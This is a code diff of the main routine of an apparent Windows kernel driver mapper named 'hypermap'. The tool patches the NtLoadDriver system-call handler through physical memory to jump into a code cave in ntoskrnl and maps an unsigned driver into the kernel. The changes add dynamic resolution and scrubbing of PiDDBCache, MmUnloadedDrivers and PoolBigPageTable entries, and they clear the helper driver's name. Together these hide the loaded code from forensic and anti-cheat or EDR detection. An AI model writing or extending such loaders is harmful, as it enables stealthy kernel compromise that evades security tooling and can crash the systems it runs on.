         auto rtl_get_version = reinterpret_cast<LONG (WINAPI*)(PRTL_OSVERSIONINFOW)>(
@@ -1347,6 +1788,7 @@ int wmain(int argc, wchar_t** argv) {
         RTL_OSVERSIONINFOW osv{};
         osv.dwOSVersionInfoSize = sizeof(osv);
         if (rtl_get_version && rtl_get_version(&osv) == 0) {
+            os_build = (uint32_t)osv.dwBuildNumber;
             LOG("OS: Windows %lu.%lu build %lu platform %lu",
                 (unsigned long)osv.dwMajorVersion, (unsigned long)osv.dwMinorVersion,
                 (unsigned long)osv.dwBuildNumber, (unsigned long)osv.dwPlatformId);
@@ -1391,6 +1833,33 @@ int wmain(int argc, wchar_t** argv) {
     }
     OK("driver validated and staged (%zu byte image)", staged.size());
     if (opt.check) {
+        wchar_t sysdir[MAX_PATH] = {};
+        GetSystemDirectoryW(sysdir, MAX_PATH);
+        std::wstring ntpath = std::wstring(sysdir) + L"\\ntoskrnl.exe";
+        pefile ntpe;
+        if (ntpe.load(to_str(ntpath).c_str())) {
+            const nt_build* nb = find_build(ntpe.timestamp());
+            LOG("nt disk image: SizeOfImage=0x%x, %u sections, TimeDateStamp=0x%08X (%s)",
+                ntpe.size_of_image(), ntpe.num_sections(), ntpe.timestamp(), nb ? nb->ver : "unknown build");
+            nt_resolved nr;
+            resolve_nt_static(ntpe, nb, os_build, nr);
+            LOG("check resolve (primary):");
+            log_nt_resolution(nr);
+            if (nb) {
+                nt_resolved dyn;
+                resolve_nt_static(ntpe, nullptr, os_build, dyn);
+                LOG("check resolve (dynamic pattern scanner, for reference):");
+                log_nt_resolution(dyn);
+            }
+            uint32_t cave_rva = 0, cave_space = 0;
+            if (get_cave(ntpe, (uint32_t)kLoaderBlob_size, &cave_rva, &cave_space))
+                OK("check: exec cave available: rva=0x%x space=0x%x (blob %u bytes)",
+                   cave_rva, cave_space, kLoaderBlob_size);
+            else
+                WARN("check: no exec cave big enough for the %u byte blob", kLoaderBlob_size);
+        } else {
+            WARN("check: cannot load disk ntoskrnl.exe");
+        }
         OK("check mode: driver parsed/staged OK; no kernel actions performed");
         finish(0);
     }
@@ -1401,11 +1870,13 @@ int wmain(int argc, wchar_t** argv) {
     bool mapped = false;
     LOADER_PARAMS lp{};
     bool handler_patched = false;
-    uint8_t orig_handler[16] = {};
-    uint64_t handler_pa = 0;
+    uint8_t orig_handler[8] = {};
+    uint64_t handler_pa = 0, handler_va = 0;
     uint64_t cave_pa = 0;
     bool cave_written = false;
     uint64_t ntb = 0, ntphys = 0;
+    const nt_build* nb = nullptr;
+    nt_resolved nres;
     pefile ntpe;
 
     bool success = false;
@@ -1416,6 +1887,10 @@ int wmain(int argc, wchar_t** argv) {
         if (!ntb) { ERR("failed to resolve ntoskrnl base"); break; }
         unsigned long long ram_kb = 0;
         GetPhysicallyInstalledSystemMemory(&ram_kb);
+        if (!ram_kb) {
+            MEMORYSTATUSEX ms{}; ms.dwLength = sizeof(ms);
+            if (GlobalMemoryStatusEx(&ms)) ram_kb = ms.ullTotalPhys / 1024ULL;
+        }
         uint64_t ram_max = ram_kb * 1024ULL;
         LOG("ntoskrnl VA base = 0x%llx, installed RAM = %llu MB", (unsigned long long)ntb, ram_kb / 1024);
         ntphys = nt_phys_base(pm, ram_max);
@@ -1426,25 +1901,66 @@ int wmain(int argc, wchar_t** argv) {
         GetSystemDirectoryW(sysdir, MAX_PATH);
         std::wstring ntpath = std::wstring(sysdir) + L"\\ntoskrnl.exe";
         if (!ntpe.load(to_str(ntpath).c_str())) { ERR("cannot load disk ntoskrnl.exe"); break; }
-        const nt_build* nb = find_build(ntpe.timestamp());
+        nb = find_build(ntpe.timestamp());
         LOG("nt disk image: SizeOfImage=0x%x, %u sections, TimeDateStamp=0x%08X (%s)",
             ntpe.size_of_image(), ntpe.num_sections(), ntpe.timestamp(), nb ? nb->ver : "unknown build");
         if (!nb)
-            WARN("no scrub offsets for this nt build - mapping will work but piddb/unloaded/poolbig scrub is skipped");
+            LOG("nt build not in kBuilds - using dynamic pattern resolution for PiDDB/PoolBig globals");
+        resolve_nt_static(ntpe, nb, os_build, nres);
+        log_nt_resolution(nres);
+
+        // live validation of resolved globals before anything in ring0 touches them
+        uint64_t piddb_lock_va = 0, piddb_table_va = 0, unloaded_va = 0;
+        if (nres.have_piddb) {
+            // known kBuilds rows come from PDB symbols and are trusted; dynamic
+            // resolutions are checked against live memory before ring0 uses them
+            bool ok = (nb != nullptr);
+            if (!ok) ok = validate_piddb_runtime(pm, ntb, ntphys, ntpe.size_of_image(),
+                                                 nres.piddb_lock_rva, nres.piddb_table_rva);
+            if (ok) {
+                piddb_lock_va = ntb + nres.piddb_lock_rva;
+                piddb_table_va = ntb + nres.piddb_table_rva;
+                OK("PiDDB globals ready (lock=0x%llx table=0x%llx, %s)",
+                   (unsigned long long)piddb_lock_va, (unsigned long long)piddb_table_va,
+                   nb ? "known build table" : "live-validated dynamic resolve");
+            } else {
+                WARN("PiDDB globals failed live validation - piddb scrub skipped for safety");
+            }
+        }
+        if (nres.have_unloaded) unloaded_va = ntb + nres.unloaded_rva;
+
+        std::vector<std::pair<uint64_t, uint64_t>> pb_cands;
+        if (nres.have_poolbig) {
+            pb_cands.push_back({ ntb + nres.poolbig_table_rva, ntb + nres.poolbig_size_rva });
+        } else if (!nres.poolbig_pairs.empty()) {
+            pb_cands = select_poolbig_runtime(pm, ntb, ntphys, ntpe.size_of_image(), nres.poolbig_pairs);
+        }
+        if (pb_cands.empty())
+            WARN("PoolBigPageTable globals not resolved for this nt build - big pool scrub will be skipped");
+        else
+            LOG("PoolBigPageTable candidates: %zu (selected table=0x%llx size=0x%llx)",
+                pb_cands.size(), (unsigned long long)pb_cands[0].first, (unsigned long long)pb_cands[0].second);
 
         uint32_t scno = sysno("NtLoadDriver");
         if (!scno) { ERR("cannot read NtLoadDriver syscall number from ntdll"); break; }
         LOG("NtLoadDriver syscall number = %u (0x%x)", scno, scno);
 
         uint32_t handler_rva = 0;
-        if (!get_handler(pm, ntpe, ntb, ntphys, scno, &handler_rva, &handler_pa)) {
+        if (!get_handler(pm, ntpe, ntb, ntphys, scno, nres.ksdt_rvas, &handler_rva, &handler_pa)) {
             ERR("failed to resolve NtLoadDriver SSDT handler");
             break;
         }
+        handler_va = ntb + handler_rva;
         LOG("NtLoadDriver handler: rva=0x%x va=0x%llx pa=0x%llx",
-            handler_rva, (unsigned long long)(ntb + handler_rva), (unsigned long long)handler_pa);
+            handler_rva, (unsigned long long)handler_va, (unsigned long long)handler_pa);
         {
-            uint8_t hb[16] = {};
+            uint8_t disk8[8] = {}, phys8[8] = {}, hb[16] = {};
+            if (ntpe.rva_read(handler_rva, disk8, 8)) {
+                if (!pm.read(handler_pa, phys8, 8) || memcmp(disk8, phys8, 8) != 0) {
+                    ERR("handler bytes in physical memory do not match disk ntoskrnl (unexpected image mapping)");
+                    break;
+                }
+            }
             pm.read(handler_pa, hb, 12);
             LOG("handler bytes: %02x %02x %02x %02x %02x %02x %02x %02x %02x %02x %02x %02x",
                 hb[0],hb[1],hb[2],hb[3],hb[4],hb[5],hb[6],hb[7],hb[8],hb[9],hb[10],hb[11]);
@@ -1473,22 +1989,21 @@ int wmain(int argc, wchar_t** argv) {
             OK("staging blob written and readback verified");
         }
 
-        if (!pm.read(handler_pa, orig_handler, 16)) { ERR("handler read failed"); break; }
+        if (handler_pa & 7) { ERR("handler address 0x%llx is not 8-byte aligned - refusing to patch", (unsigned long long)handler_pa); break; }
+        if (!pm.read(handler_pa, orig_handler, 8)) { ERR("handler read failed"); break; }
         {
-            uint8_t patch16[16];
-            memcpy(patch16, orig_handler, 16);
-            patch16[0] = 0x48; patch16[1] = 0xB8;
-            uint64_t target = cave_va + kLoaderEntryOff;
-            memcpy(patch16 + 2, &target, 8);
-            patch16[10] = 0xFF; patch16[11] = 0xE0; // mov rax, target ; jmp rax
-            // full 16 bytes, 12..15 is ret + padding. was wiping it with short writes before
-            if (!pm.write(handler_pa, patch16, 16)) { ERR("handler patch write failed"); break; }
+            // 5-byte rel32 jmp + 3 NOPs fits in a single 8-byte physical write, so the
+            // prologue is never left half-patched. both addresses live in nt image.
+            int64_t rel = (int64_t)(cave_va + kLoaderEntryOff) - (int64_t)(handler_va + 5);
+            if (rel < INT32_MIN || rel > INT32_MAX) { ERR("code cave out of rel32 range from handler"); break; }
+            uint8_t patch8[8] = { 0xE9, 0, 0, 0, 0, 0x90, 0x90, 0x90 };
+            int32_t rel32 = (int32_t)rel;
+            memcpy(patch8 + 1, &rel32, 4);
+            if (!pm.write(handler_pa, patch8, 8)) { ERR("handler patch write failed"); break; }
             handler_patched = true;
-            uint8_t rb[16] = {};
-            pm.read(handler_pa, rb, 16);
-            if (memcmp(rb, patch16, 16) != 0) { ERR("handler patch readback mismatch"); break; }
-            OK("handler patched (jmp -> staging blob, tail preserved)");
-            //DBG("patched at 0x%llx -> 0x%llx", handler_pa, target);
+            uint8_t rb[8] = {};
+            if (!pm.read(handler_pa, rb, 8) || memcmp(rb, patch8, 8) != 0) { ERR("handler patch readback mismatch"); break; }
+            OK("handler patched (8-byte rel32 jmp -> staging blob)");
         }
 
         lp = {};
@@ -1498,18 +2013,26 @@ int wmain(int argc, wchar_t** argv) {
         lp.nt_base = ntb;
         lp.hal_base = 0;
         lp.entry_rva = pd.entry_rva;
-        lp.piddb_lock_va = nb ? ntb + nb->piddb_lock : 0;
-        lp.piddb_table_va = nb ? ntb + nb->piddb_table : 0;
-        lp.unloaded_va = nb ? ntb + nb->unloaded : 0;
+        lp.piddb_lock_va = piddb_lock_va;
+        lp.piddb_table_va = piddb_table_va;
+        lp.unloaded_va = unloaded_va;
         lp.nt_image_size = ntpe.size_of_image();
         lp.dpc_blob_va = (uint64_t)kDpcBlob;
         lp.dpc_blob_size = kDpcBlob_size;
         lp.dpc_entry_off = kDpcEntryOff;
-        lp.poolbig_table_va = nb ? ntb + nb->poolbig_table : 0;
-        lp.poolbig_size_va = nb ? ntb + nb->poolbig_size : 0;
-        LOG("params: image=0x%llx size=0x%x entry=0x%x dpc_blob=0x%x(+0x%x) poolbig_table=0x%llx",
+        lp.poolbig_table_va = pb_cands.empty() ? 0 : pb_cands[0].first;
+        lp.poolbig_size_va = pb_cands.empty() ? 0 : pb_cands[0].second;
+        lp.poolbig_stride = nres.poolbig_stride ? nres.poolbig_stride : 0x18;
+        lp.poolbig_cand_count = 0;
+        for (size_t k = 0; k < pb_cands.size() && k < 8; k++) {
+            lp.poolbig_cand[k * 2] = pb_cands[k].first;
+            lp.poolbig_cand[k * 2 + 1] = pb_cands[k].second;
+            lp.poolbig_cand_count = k + 1;
+        }
+        LOG("params: image=0x%llx size=0x%x entry=0x%x dpc_blob=0x%x(+0x%x) poolbig_table=0x%llx cand=%llu stride=0x%llx",
             (unsigned long long)lp.user_image, lp.image_size, pd.entry_rva,
-            kDpcBlob_size, kDpcEntryOff, (unsigned long long)lp.poolbig_table_va);
+            kDpcBlob_size, kDpcEntryOff, (unsigned long long)lp.poolbig_table_va,
+            (unsigned long long)lp.poolbig_cand_count, (unsigned long long)lp.poolbig_stride);
 
         typedef NTSTATUS (NTAPI* fn_nt_load_driver_t)(PUNICODE_STRING);
         HMODULE ntdll = GetModuleHandleW(L"ntdll.dll");
@@ -1521,16 +2044,17 @@ int wmain(int argc, wchar_t** argv) {
         NTSTATUS syscall_ret = pNtLoadDriver(reinterpret_cast<PUNICODE_STRING>(&lp));
         LOG("syscall returned 0x%08X (%s)", (uint32_t)syscall_ret, stat_str((uint32_t)syscall_ret));
 
-        if (!pm.write(handler_pa, orig_handler, 16)) ERR("FAILED to restore handler bytes!");
-        else {
-            uint8_t rb[16] = {};
-            pm.read(handler_pa, rb, 16);
-            if (memcmp(rb, orig_handler, 16) == 0) OK("handler restored and verified (16 bytes)");
-            else ERR("handler restore readback mismatch!");
+        // restore immediately; only report cleared + wipe the cave when the original
+        // prologue is confirmed back by readback. if restore fails the cave MUST stay
+        // intact so the still-installed jmp lands on valid code instead of zeroed pool.
+        if (restore_handler_bytes(pm, handler_pa, orig_handler, 8, 12)) {
+            handler_patched = false;
+            OK("handler restored and verified (8 bytes)");
+        } else {
+            ERR("CRITICAL: failed to restore NtLoadDriver handler after 12 attempts!");
         }
-        handler_patched = false;
 
-        {
+        if (!handler_patched) {
             std::vector<uint8_t> zeros(kLoaderBlob_size, 0);
             if (!pm.write(cave_pa, zeros.data(), zeros.size())) ERR("cave wipe failed");
             else {
@@ -1540,6 +2064,8 @@ int wmain(int argc, wchar_t** argv) {
                 if (allz) OK("code cave wiped and verified zero");
                 else ERR("code cave wipe verification failed");
             }
+        } else {
+            WARN("code cave left intact (handler still redirects to it; blob rejects foreign calls cleanly)");
         }
 
         LOG("staging status = %llu (0=OK, 1=alloc, 2=reloc, 3=import module, 4=import func, 5=bad params)",
@@ -1547,7 +2073,7 @@ int wmain(int argc, wchar_t** argv) {
         LOG("alloc_base = 0x%llx, alloc_total = 0x%llx, entry_rva = 0x%x",
             (unsigned long long)lp.alloc_base, (unsigned long long)lp.alloc_total, pd.entry_rva);
         LOG("driver_status = 0x%08X (%s)", (uint32_t)lp.driver_status, stat_str((uint32_t)lp.driver_status));
-        LOG("scrub_status = 0x%llx (piddb_del=%d unloaded_clear=%d dpc_armed=%d dpc_blob=%d piddb_skip=%d unloaded_skip=%d dpc_skip=%d)",
+        LOG("scrub_status = 0x%llx (piddb_del=%d unloaded_clear=%d dpc_armed=%d dpc_blob=%d piddb_skip=%d unloaded_skip=%d dpc_skip=%d name_cleared=%d name_skip=%d)",
             (unsigned long long)lp.scrub_status,
             (lp.scrub_status & LP_SCRUB_PIDDB_DELETED) ? 1 : 0,
             (lp.scrub_status & LP_SCRUB_UNLOADED_CLEAR) ? 1 : 0,
@@ -1555,7 +2081,13 @@ int wmain(int argc, wchar_t** argv) {
             (lp.scrub_status & LP_SCRUB_DPC_BLOB_COPY) ? 1 : 0,
             (lp.scrub_status & LP_SCRUB_PIDDB_SKIPPED) ? 1 : 0,
             (lp.scrub_status & LP_SCRUB_UNLOADED_SKIP) ? 1 : 0,
-            (lp.scrub_status & LP_SCRUB_DPC_SKIPPED) ? 1 : 0);
+            (lp.scrub_status & LP_SCRUB_DPC_SKIPPED) ? 1 : 0,
+            (lp.scrub_status & LP_SCRUB_NAME_CLEARED) ? 1 : 0,
+            (lp.scrub_status & LP_SCRUB_NAME_SKIPPED) ? 1 : 0);
+        if (lp.scrub_status & LP_SCRUB_NAME_CLEARED)
+            OK("helper driver BaseDllName cleared before unload (MiRememberUnloadedDriver will skip it)");
+        if (lp.scrub_status & LP_SCRUB_NAME_SKIPPED)
+            WARN("helper driver name could not be cleared before unload (MmUnloadedDrivers trace relies on DPC scrub)");
         LOG("diag: piddb_total=%llu piddb_flags=0x%llx (found=%llu deleted=%llu namebytes=%llu) valid=%llu",
             (unsigned long long)lp.diag[LP_DIAG_PIDDB_TOTAL],
             (unsigned long long)lp.diag[LP_DIAG_PIDDB_FLAGS],
@@ -1570,7 +2102,7 @@ int wmain(int argc, wchar_t** argv) {
         LOG("diag: entry method=%llu (1=fake DRIVER_OBJECT, 2=IoCreateDriver fallback, 3=raw NULL call), extra=0x%llx",
             (unsigned long long)lp.diag[LP_DIAG_ENTRY_METHOD], (unsigned long long)lp.diag[LP_DIAG_EXTRA]);
         if (lp.diag[LP_DIAG_ENTRY_METHOD] == 2)
-            WARN("IoCreateDriver fallback used: an object named \\Driver\\<random> was created (ObReferenceObjectByName or exports failed)");
+            WARN("IoCreateDriver fallback used: a driver object named \\Driver\\hypermap was created by the I/O manager");
         if (lp.diag[LP_DIAG_ENTRY_METHOD] == 3)
             WARN("raw NULL DriverObject call used: driver must not dereference DriverObject/RegistryPath");
         {
@@ -1580,11 +2112,11 @@ int wmain(int argc, wchar_t** argv) {
             if (mod16[0]) LOG("diag: failing import module='%s' function='%s'", mod16, fn16);
         }
         if (lp.scrub_status & LP_SCRUB_PIDDB_SKIPPED)
-            WARN("PiDDBCache scrub was SKIPPED (nt RVA validation failed for this nt build - re-derive RVA_PIDDB_TABLE/RVA_PIDDB_LOCK)");
+            WARN("PiDDBCache scrub was SKIPPED (globals not safely resolved/validated for this nt build)");
         if (lp.scrub_status & LP_SCRUB_UNLOADED_SKIP)
-            WARN("MmUnloadedDrivers scrub was SKIPPED (unloaded pointer validation failed - re-derive RVA_UNLOADED_PTR)");
+            WARN("MmUnloadedDrivers array scrub was SKIPPED (no verified MmUnloadedDrivers offset for this nt build; pre-unload name clear covers new traces)");
         if ((lp.scrub_status & LP_SCRUB_DPC_SKIPPED) && !(lp.scrub_status & LP_SCRUB_DPC_ARMED))
-            WARN("deferred scrub DPC was SKIPPED (check dpc blob / exports)");
+            WARN("deferred scrub DPC was SKIPPED (no verified MmUnloadedDrivers offset or dpc blob/exports missing)");
         if (lp.status == LP_STATUS_OK && lp.alloc_base) {
             mapped = true;
             OK("driver MAPPED at kernel VA 0x%llx", (unsigned long long)lp.alloc_base);
@@ -1597,19 +2129,26 @@ int wmain(int argc, wchar_t** argv) {
             else WARN("mapped image header NOT verified zero (marker=0x%llx)", (unsigned long long)lp.verify_marker);
             if (lp.bigpool_status == 1) OK("PoolBigPageTable entry cleared (executable pool allocation hidden)");
             else if (lp.bigpool_status == 2) WARN("PoolBigPageTable entry found but size/tag validation failed - not cleared");
-            else if (lp.bigpool_status == 0x10 && !nb) LOG("PoolBigPageTable cleanup skipped (unknown nt build)");
+            else if (lp.bigpool_status == 0x10) WARN("PoolBigPageTable cleanup skipped (table global not resolved for this nt build)");
+            else if (lp.bigpool_status == 0x11) WARN("PoolBigPageTable size invalid - not cleared");
+            else if (lp.bigpool_status == 0x12) WARN("PoolBigPageTable entry probe hit invalid memory - not cleared");
             else WARN("PoolBigPageTable entry not found/not cleared (status=%llu)", (unsigned long long)lp.bigpool_status);
         }
         success = mapped;
     } while (false);
 
     if (handler_patched) {
-        pm.write(handler_pa, orig_handler, 16);
-        ERR("handler restored in error path");
+        if (restore_handler_bytes(pm, handler_pa, orig_handler, 8, 12)) {
+            handler_patched = false;
+            OK("handler restored and verified in error path (8 bytes)");
+        } else {
+            ERR("CRITICAL: error-path handler restore failed after 12 attempts - reboot Windows now!");
+            hint("NtLoadDriver handler could not be restored; reboot Windows now (the code cave was left intact so foreign NtLoadDriver calls fail cleanly instead of crashing)");
+        }
     }
-    if (cave_written && !success) {
+    if (cave_written && !handler_patched) {
         std::vector<uint8_t> zeros(kLoaderBlob_size, 0);
-        pm.write(cave_pa, zeros.data(), zeros.size());
+        if (!pm.write(cave_pa, zeros.data(), zeros.size())) WARN("error-path cave wipe failed");
     }
 
     pm.close();
@@ -1621,8 +2160,10 @@ int wmain(int argc, wchar_t** argv) {
             Sleep(1000);
             DBG("deferred scrub wait: %d/11 s", i + 1);
         }
-    } else if (mapped) {
+    } else if (mapped && !(lp.scrub_status & LP_SCRUB_NAME_CLEARED)) {
         WARN("deferred scrub DPC was not armed; MmUnloadedDrivers may still contain pwrmon.sys");
+    } else if (mapped) {
+        LOG("unloaded-driver name was cleared before unload; no MmUnloadedDrivers entry expected");
     }
 
     if (!success) hint("mapping failed, check hypermap.log");
